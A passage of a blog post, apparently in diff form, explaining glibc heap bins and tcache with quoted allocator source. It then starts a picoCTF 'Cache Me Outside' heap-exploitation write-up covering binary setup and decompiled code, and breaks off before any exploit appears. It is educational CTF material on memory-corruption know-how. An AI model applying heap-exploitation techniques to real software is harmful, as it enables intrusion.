+<p>By the way, the <code>mfastbinptr</code> specified here appears to be defined as a pointer to the <code>malloc_chunk</code> struct.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#ifndef</span> <span style="color:var(--astro-code-token-function)">DEFAULT_MXFAST</span>
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">DEFAULT_MXFAST</span>     (<span style="color:var(--astro-code-token-constant)">64</span> <span style="color:var(--astro-code-token-keyword)">*</span> SIZE_SZ <span style="color:var(--astro-code-token-keyword)">/</span> <span style="color:var(--astro-code-token-constant)">4</span>)
+<span style="color:var(--astro-code-token-keyword)">#endif</span>
+
+<span style="color:var(--astro-code-token-comment)">/* The maximum fastbin request size we support */</span>
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">MAX_FAST_SIZE</span>     (<span style="color:var(--astro-code-token-constant)">80</span> <span style="color:var(--astro-code-token-keyword)">*</span> SIZE_SZ <span style="color:var(--astro-code-token-keyword)">/</span> <span style="color:var(--astro-code-token-constant)">4</span>)
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">NFASTBINS</span>  (<span style="color:var(--astro-code-token-function)">fastbin_index</span> (<span style="color:var(--astro-code-token-function)">request2size</span> (MAX_FAST_SIZE)) <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-constant)">1</span>)
+
+<span style="color:var(--astro-code-token-comment)">/* Maximum size of memory handled in fastbins.  */</span>
+<span style="color:var(--astro-code-token-keyword)">static</span> INTERNAL_SIZE_T global_max_fast;
+
+<span style="color:var(--astro-code-token-comment)">/*</span>
+<span style="color:var(--astro-code-token-comment)">   Set value of max_fast.</span>
+<span style="color:var(--astro-code-token-comment)">   Use impossibly small value if 0.</span>
+<span style="color:var(--astro-code-token-comment)">   Precondition: there are no existing fastbin chunks in the main arena.</span>
+<span style="color:var(--astro-code-token-comment)">   Since do_check_malloc_state () checks this, we call malloc_consolidate ()</span>
+<span style="color:var(--astro-code-token-comment)">   before changing max_fast.  Note other arenas will leak their fast bin</span>
+<span style="color:var(--astro-code-token-comment)">   entries if max_fast is reduced.</span>
+<span style="color:var(--astro-code-token-comment)"> */</span>
+
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">set_max_fast</span>(s) \
+  global_max_fast <span style="color:var(--astro-code-token-keyword)">=</span> (((<span style="color:var(--astro-code-token-keyword)">size_t</span>) (s) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> MALLOC_ALIGN_MASK <span style="color:var(--astro-code-token-keyword)">-</span> SIZE_SZ)\
+                     <span style="color:var(--astro-code-token-keyword)">?</span> MIN_CHUNK_SIZE <span style="color:var(--astro-code-token-keyword)">/</span> <span style="color:var(--astro-code-token-constant)">2</span> <span style="color:var(--astro-code-token-keyword)">:</span> ((s <span style="color:var(--astro-code-token-keyword)">+</span> SIZE_SZ) <span style="color:var(--astro-code-token-keyword)">&amp;</span> <span style="color:var(--astro-code-token-keyword)">~</span>MALLOC_ALIGN_MASK))
+
+<span style="color:var(--astro-code-token-keyword)">typedef</span> <span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk <span style="color:var(--astro-code-token-keyword)">*</span>mfastbinptr;
+
+<span style="color:var(--astro-code-token-keyword)">struct</span> malloc_state
+{
+<span style="color:var(--astro-code-token-comment)">  /* Fastbins */</span>
+  mfastbinptr fastbinsY[NFASTBINS];
+};
+</code></pre>
+<p><code>fastbinsY</code> can manage chunks up to 0xb0 bytes, but in practice it seems that <code>0x80</code>, defined by the <code>global_max_fast</code> macro, is set.</p>
+<p><code>fastbinsY</code> is an array with 10 elements, where <code>fastbinsY[0]</code> manages the minimum size of 0x20 bytes and the following elements manage 0x30, 0x40, and so on in 0x10-byte increments.</p>
+<p>Therefore, since 0x80 is the default maximum value, only elements 0 through 6 of <code>fastbinsY</code> are generally used.</p>
+<p>For chunks managed in fastbin, the <code>P: PREV_INUSE</code> bit in the low byte of <code>Size of next chunk, in bytes</code> remains set.</p>
+<p>In other words, the chunk is still regarded as being in use.</p>
+<p>With Pwngdb, you can inspect the state of fastbin as follows.</p>
+<p><img src="/media/2022-07-06-ctf-learning-heap/image-20220710110807096.png" alt="image-20220710110807096"></p>
+<h2 id="unsortedbin">unsortedbin</h2>
+<p>Freed chunks are eventually sorted into smallbin or largebin, but before that unsortedbin is used for temporary management. (<code>unsorted_chunks</code> basically acts as a queue.)</p>
+<p>Note that the <code>NON_MAIN_ARENA</code> flag is not set for unsorted chunks.</p>
+<p><code>unsorted_chunks</code> is defined by the following macro, which corresponds to <code>bin_at(1)</code>, that is, <code>bins[0]</code> and <code>bins[1]</code>.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-comment)">/*</span>
+<span style="color:var(--astro-code-token-comment)">   Unsorted chunks</span>
+
+<span style="color:var(--astro-code-token-comment)">    All remainders from chunk splits, as well as all returned chunks,</span>
+<span style="color:var(--astro-code-token-comment)">    are first placed in the "unsorted" bin. They are then placed</span>
+<span style="color:var(--astro-code-token-comment)">    in regular bins after malloc gives them ONE chance to be used before</span>
+<span style="color:var(--astro-code-token-comment)">    binning. So, basically, the unsorted_chunks list acts as a queue,</span>
+<span style="color:var(--astro-code-token-comment)">    with chunks being placed on it in free (and malloc_consolidate),</span>
+<span style="color:var(--astro-code-token-comment)">    and taken off (to be either used or placed in bins) in malloc.</span>
+
+<span style="color:var(--astro-code-token-comment)">    The NON_MAIN_ARENA flag is never set for unsorted chunks, so it</span>
+<span style="color:var(--astro-code-token-comment)">    does not have to be taken into account in size comparisons.</span>
+<span style="color:var(--astro-code-token-comment)"> */</span>
+
+<span style="color:var(--astro-code-token-comment)">/* The otherwise unindexable 1-bin is used to hold unsorted chunks. */</span>
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">unsorted_chunks</span>(M)          (<span style="color:var(--astro-code-token-function)">bin_at</span> (M<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-constant)">1</span>))
+</code></pre>
+<h2 id="smallbin">smallbin</h2>
+<p>smallbin manages chunks whose size is smaller than <code>MIN_LARGE_SIZE</code>.</p>
+<p>By default, chunks smaller than 0x400 bytes are managed by smallbin.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-comment)">/*</span>
+<span style="color:var(--astro-code-token-comment)">   Indexing</span>
+
+<span style="color:var(--astro-code-token-comment)">    Bins for sizes &lt; 512 bytes contain chunks of all the same size, spaced</span>
+<span style="color:var(--astro-code-token-comment)">    8 bytes apart. Larger bins are approximately logarithmically spaced:</span>
+
+<span style="color:var(--astro-code-token-comment)">    64 bins of size       8</span>
+<span style="color:var(--astro-code-token-comment)">    32 bins of size      64</span>
+<span style="color:var(--astro-code-token-comment)">    16 bins of size     512</span>
+<span style="color:var(--astro-code-token-comment)">     8 bins of size    4096</span>
+<span style="color:var(--astro-code-token-comment)">     4 bins of size   32768</span>
+<span style="color:var(--astro-code-token-comment)">     2 bins of size  262144</span>
+<span style="color:var(--astro-code-token-comment)">     1 bin  of size what's left</span>
+
+<span style="color:var(--astro-code-token-comment)">    There is actually a little bit of slop in the numbers in bin_index</span>
+<span style="color:var(--astro-code-token-comment)">    for the sake of speed. This makes no difference elsewhere.</span>
+
+<span style="color:var(--astro-code-token-comment)">    The bins top out around 1MB because we expect to service large</span>
+<span style="color:var(--astro-code-token-comment)">    requests via mmap.</span>
+
+<span style="color:var(--astro-code-token-comment)">    Bin 0 does not exist.  Bin 1 is the unordered list; if that would be</span>
+<span style="color:var(--astro-code-token-comment)">    a valid chunk size the small bins are bumped up one.</span>
+<span style="color:var(--astro-code-token-comment)"> */</span>
+
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">NBINS</span>             <span style="color:var(--astro-code-token-constant)">128</span>
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">NSMALLBINS</span>         <span style="color:var(--astro-code-token-constant)">64</span>
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">SMALLBIN_WIDTH</span>    MALLOC_ALIGNMENT
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">SMALLBIN_CORRECTION</span> (MALLOC_ALIGNMENT <span style="color:var(--astro-code-token-keyword)">&gt;</span> CHUNK_HDR_SZ)
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">MIN_LARGE_SIZE</span>    ((NSMALLBINS <span style="color:var(--astro-code-token-keyword)">-</span> SMALLBIN_CORRECTION) <span style="color:var(--astro-code-token-keyword)">*</span> SMALLBIN_WIDTH)
+</code></pre>
+<p>Unlike unsortedbin, a single bin contains only chunks of the same size.</p>
+<p>Since the minimum chunk size is 0x20, chunks ranging from 0x20 bytes to 0x3f0 bytes are managed as smallbins. (In other words, the bins used are <code>bin_at(2)</code> through <code>bin_at(63)</code>.)</p>
+<p>The <code>smallbin_index</code> below is the macro used to determine the appropriate smallbin index from a chunk size.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">smallbin_index</span>(sz) \
+  ((SMALLBIN_WIDTH <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-keyword)">?</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">4</span>) <span style="color:var(--astro-code-token-keyword)">:</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">3</span>))\
+   <span style="color:var(--astro-code-token-keyword)">+</span> SMALLBIN_CORRECTION)
+</code></pre>
+<h2 id="largebin">largebin</h2>
+<p>All chunks of 0x400 bytes or more are handled by largebin. (There is no upper limit on chunk size for largebin.)</p>
+<p>In largebin, chunks in a certain size range are linked in descending order within a single bin.</p>
+<p>The macros for determining a bin index from a largebin chunk size are defined as follows.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">largebin_index_32</span>(sz)                                                \
+  (((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">6</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">38</span>) <span style="color:var(--astro-code-token-keyword)">?</span>  <span style="color:var(--astro-code-token-constant)">56</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">6</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   ((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">9</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">20</span>) <span style="color:var(--astro-code-token-keyword)">?</span>  <span style="color:var(--astro-code-token-constant)">91</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">9</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   ((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">12</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">10</span>) <span style="color:var(--astro-code-token-keyword)">?</span> <span style="color:var(--astro-code-token-constant)">110</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">12</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   ((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">15</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">4</span>) <span style="color:var(--astro-code-token-keyword)">?</span> <span style="color:var(--astro-code-token-constant)">119</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">15</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   ((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">18</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">2</span>) <span style="color:var(--astro-code-token-keyword)">?</span> <span style="color:var(--astro-code-token-constant)">124</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">18</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   <span style="color:var(--astro-code-token-constant)">126</span>)
+
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">largebin_index_32_big</span>(sz)                                            \
+  (((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">6</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">45</span>) <span style="color:var(--astro-code-token-keyword)">?</span>  <span style="color:var(--astro-code-token-constant)">49</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">6</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   ((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">9</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">20</span>) <span style="color:var(--astro-code-token-keyword)">?</span>  <span style="color:var(--astro-code-token-constant)">91</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">9</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   ((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">12</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">10</span>) <span style="color:var(--astro-code-token-keyword)">?</span> <span style="color:var(--astro-code-token-constant)">110</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">12</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   ((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">15</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">4</span>) <span style="color:var(--astro-code-token-keyword)">?</span> <span style="color:var(--astro-code-token-constant)">119</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">15</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   ((((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">18</span>) <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-constant)">2</span>) <span style="color:var(--astro-code-token-keyword)">?</span> <span style="color:var(--astro-code-token-constant)">124</span> <span style="color:var(--astro-code-token-keyword)">+</span> (((<span style="color:var(--astro-code-token-keyword)">unsigned</span> <span style="color:var(--astro-code-token-keyword)">long</span>) (sz)) <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> <span style="color:var(--astro-code-token-constant)">18</span>) <span style="color:var(--astro-code-token-keyword)">:</span>\
+   <span style="color:var(--astro-code-token-constant)">126</span>)
+</code></pre>
+<p>The bins used are in the range from <code>bin_at(64)</code> to <code>bin_at(126)</code>.</p>
+<p>The <code>fd_nextsize</code> and <code>bk_nextsize</code> fields contained in the chunk are used to efficiently search for the target chunk within the largebin circular list.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-comment)">/* Only used for large blocks: pointer to next larger size.  */</span>
+<span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk<span style="color:var(--astro-code-token-keyword)">*</span> fd_nextsize;<span style="color:var(--astro-code-token-comment)"> /* double links -- used only if free. */</span>
+<span style="color:var(--astro-code-token-keyword)">struct</span> malloc_chunk<span style="color:var(--astro-code-token-keyword)">*</span> bk_nextsize;
+</code></pre>
+<h2 id="tcache">tcache</h2>
+<p>tcache is a mechanism added in glibc-2.26 for caching freed chunks on a per-thread basis.</p>
+<p>For that reason, tcache is not managed inside an arena.</p>
+<p>One tcache is created per thread and is kept independently on TLS.</p>
+<p>Chunks are also managed not as <code>malloc_chunk</code> but as a singly linked list of <code>tcache_entry</code> structures.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-comment)">/* We overlay this structure on the user-data portion of a chunk when</span>
+<span style="color:var(--astro-code-token-comment)">   the chunk is stored in the per-thread cache.  */</span>
+<span style="color:var(--astro-code-token-keyword)">typedef</span> <span style="color:var(--astro-code-token-keyword)">struct</span> tcache_entry
+{
+  <span style="color:var(--astro-code-token-keyword)">struct</span> tcache_entry <span style="color:var(--astro-code-token-keyword)">*</span>next;
+<span style="color:var(--astro-code-token-comment)">  /* This field exists to detect double frees.  */</span>
+  <span style="color:var(--astro-code-token-keyword)">uintptr_t</span> key;
+} tcache_entry;
+
+<span style="color:var(--astro-code-token-comment)">/* There is one of these for each thread, which contains the</span>
+<span style="color:var(--astro-code-token-comment)">   per-thread cache (hence "tcache_perthread_struct").  Keeping</span>
+<span style="color:var(--astro-code-token-comment)">   overall size low is mildly important.  Note that COUNTS and ENTRIES</span>
+<span style="color:var(--astro-code-token-comment)">   are redundant (we could have just counted the linked list each</span>
+<span style="color:var(--astro-code-token-comment)">   time), this is for performance reasons.  */</span>
+<span style="color:var(--astro-code-token-keyword)">typedef</span> <span style="color:var(--astro-code-token-keyword)">struct</span> tcache_perthread_struct
+{
+  <span style="color:var(--astro-code-token-keyword)">uint16_t</span> counts[TCACHE_MAX_BINS];
+  tcache_entry <span style="color:var(--astro-code-token-keyword)">*</span>entries[TCACHE_MAX_BINS];
+} tcache_perthread_struct;
+</code></pre>
+<p>The maximum chunk size that tcache can manage is up to 0x410 bytes.</p>
+<p>Also, the <code>key</code> in <code>tcache_entry</code> stores the start address of the <code>tcache_perthread_struct</code> to which the cache belongs.</p>
+<p>This key is used to detect Double Free.</p>
+<h2 id="heap-exploit-practice">Heap Exploit Practice</h2>
+<h3 id="picoctf--cache-me-outside">picoCTF:  Cache Me Outside</h3>
+<p>If you try to run the provided binary normally, you get an error that is hard to make sense of.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">LD_PRELOAD=./libc.so.6</span> <span style="color:var(--astro-code-token-string)">./heapedit</span>
+<span style="color:var(--astro-code-token-function)">Inconsistency</span> <span style="color:var(--astro-code-token-string)">detected</span> <span style="color:var(--astro-code-token-string)">by</span> <span style="color:var(--astro-code-token-string)">ld.so:</span> <span style="color:var(--astro-code-token-string)">dl-call-libc-early-init.c:</span> <span style="color:var(--astro-code-token-string)">37:</span> <span style="color:var(--astro-code-token-string)">_dl_call_libc_early_init:</span> <span style="color:var(--astro-code-token-string)">Assertion</span> <span style="color:var(--astro-code-token-string-expression)">`</span><span style="color:var(--astro-code-token-function)">sym</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">!=</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-string)">NULL</span><span style="color:var(--astro-code-token-string-expression)">' failed!</span>
+</code></pre>
+<p>Apparently the linker version did not match, so I used <code>pwninit</code>.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">pwninit</span>
+<span style="color:var(--astro-code-token-function)">bin:</span> <span style="color:var(--astro-code-token-string)">./heapedit</span>
+<span style="color:var(--astro-code-token-function)">libc:</span> <span style="color:var(--astro-code-token-string)">./libc.so.6</span>
+<span style="color:var(--astro-code-token-function)">ld:</span> <span style="color:var(--astro-code-token-string)">./ld-2.27.so</span>
+
+<span style="color:var(--astro-code-token-function)">unstripping</span> <span style="color:var(--astro-code-token-string)">libc</span>
+<span style="color:var(--astro-code-token-function)">https://launchpad.net/ubuntu/+archive/primary/+files//libc6-dbg_2.27-3ubuntu1.2_amd64.deb</span>
+<span style="color:var(--astro-code-token-function)">warning:</span> <span style="color:var(--astro-code-token-string)">failed</span> <span style="color:var(--astro-code-token-string)">unstripping</span> <span style="color:var(--astro-code-token-string)">libc:</span> <span style="color:var(--astro-code-token-string)">failed</span> <span style="color:var(--astro-code-token-string)">running</span> <span style="color:var(--astro-code-token-string)">eu-unstrip,</span> <span style="color:var(--astro-code-token-string)">please</span> <span style="color:var(--astro-code-token-string)">install</span> <span style="color:var(--astro-code-token-string)">elfutils:</span> <span style="color:var(--astro-code-token-string)">No</span> <span style="color:var(--astro-code-token-string)">such</span> <span style="color:var(--astro-code-token-string)">file</span> <span style="color:var(--astro-code-token-string)">or</span> <span style="color:var(--astro-code-token-string)">directory</span> (os <span style="color:var(--astro-code-token-string)">error</span> <span style="color:var(--astro-code-token-constant)">2</span>)
+<span style="color:var(--astro-code-token-function)">setting</span> <span style="color:var(--astro-code-token-string)">./ld-2.27.so</span> <span style="color:var(--astro-code-token-string)">executable</span>
+<span style="color:var(--astro-code-token-function)">copying</span> <span style="color:var(--astro-code-token-string)">./heapedit</span> <span style="color:var(--astro-code-token-string)">to</span> <span style="color:var(--astro-code-token-string)">./heapedit_patched</span>
+<span style="color:var(--astro-code-token-function)">running</span> <span style="color:var(--astro-code-token-string)">patchelf</span> <span style="color:var(--astro-code-token-string)">on</span> <span style="color:var(--astro-code-token-string)">./heapedit_patched</span>
+<span style="color:var(--astro-code-token-function)">writing</span> <span style="color:var(--astro-code-token-string)">solve.py</span> <span style="color:var(--astro-code-token-string)">stub</span>
+</code></pre>
+<p>However, even when I ran the binary patched by <code>pwninit</code>, it segfaulted and I got stuck.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">./heapedit_patched</span> 
+<span style="color:var(--astro-code-token-function)">Segmentation</span> <span style="color:var(--astro-code-token-string)">fault</span>
+</code></pre>
+<p>Apparently it could not run because <code>flag.txt</code> did not exist.</p>
+<pre><code>$ ltrace ./heapedit_patched 
+setbuf(0x7f033fedd760, 0)                                                    = &lt;void&gt;
+fopen("flag.txt", "r")                                                       = 0
+fgets( &lt;no return ...&gt;
+--- SIGSEGV (Segmentation fault) ---
++++ killed by SIGSEGV +++
+</code></pre>
+<p>So after creating <code>flag.txt</code>, it started working for the time being.</p>
+<p><img src="/media/2022-07-06-ctf-learning-heap/image-20220705204418762.png" alt="image-20220705204418762"></p>
+<p>Since I still did not really understand what had changed, I took an elfdiff.</p>
+<p><img src="/media/2022-07-06-ctf-learning-heap/image-20220705211712329.png" alt="image-20220705211712329"></p>
+<p>From here, I actually solved the challenge.</p>
+<p>Looking at the decompiled binary, after calling <code>malloc</code> eight times it performs some processing, rewrites the value at the address I specify, then performs a ninth <code>malloc</code>, and it seems to print the data portion of that address with <code>  puts((char *)((long)local_80 + 0x10));</code>.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">  <span style="color:var(--astro-code-token-keyword)">for</span> (local_a4 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>; local_a4 <span style="color:var(--astro-code-token-keyword)">&lt;</span> <span style="color:var(--astro-code-token-constant)">7</span>; local_a4 <span style="color:var(--astro-code-token-keyword)">=</span> local_a4 <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-constant)">1</span>) {
+    local_98 <span style="color:var(--astro-code-token-keyword)">=</span> (undefined8 <span style="color:var(--astro-code-token-keyword)">*</span>)<span style="color:var(--astro-code-token-function)">malloc(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">80</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-keyword)">if</span> (local_a0 <span style="color:var(--astro-code-token-keyword)">==</span> (undefined8 <span style="color:var(--astro-code-token-keyword)">*</span>)<span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">0</span>) {
+      local_a0 <span style="color:var(--astro-code-token-keyword)">=</span> local_98;
+    }
+    <span style="color:var(--astro-code-token-keyword)">*</span>local_98 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">73746172676e6f43</span>;
+    local_98[<span style="color:var(--astro-code-token-constant)">1</span>] <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">662072756f592021</span>;
+    local_98[<span style="color:var(--astro-code-token-constant)">2</span>] <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">203a73692067616c</span>;
+    <span style="color:var(--astro-code-token-keyword)">*</span>(undefined <span style="color:var(--astro-code-token-keyword)">*</span>)(local_98 <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-constant)">3</span>) <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+    <span style="color:var(--astro-code-token-function)">strcat((</span><span style="color:var(--astro-code-token-keyword)">char</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-function)">)local_98</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)">local_58)</span>;
+  }
+
+  local_88 <span style="color:var(--astro-code-token-keyword)">=</span> (undefined8 <span style="color:var(--astro-code-token-keyword)">*</span>)<span style="color:var(--astro-code-token-function)">malloc</span>(<span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">80</span>);
+  <span style="color:var(--astro-code-token-keyword)">*</span>local_88 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">5420217972726f53</span>;
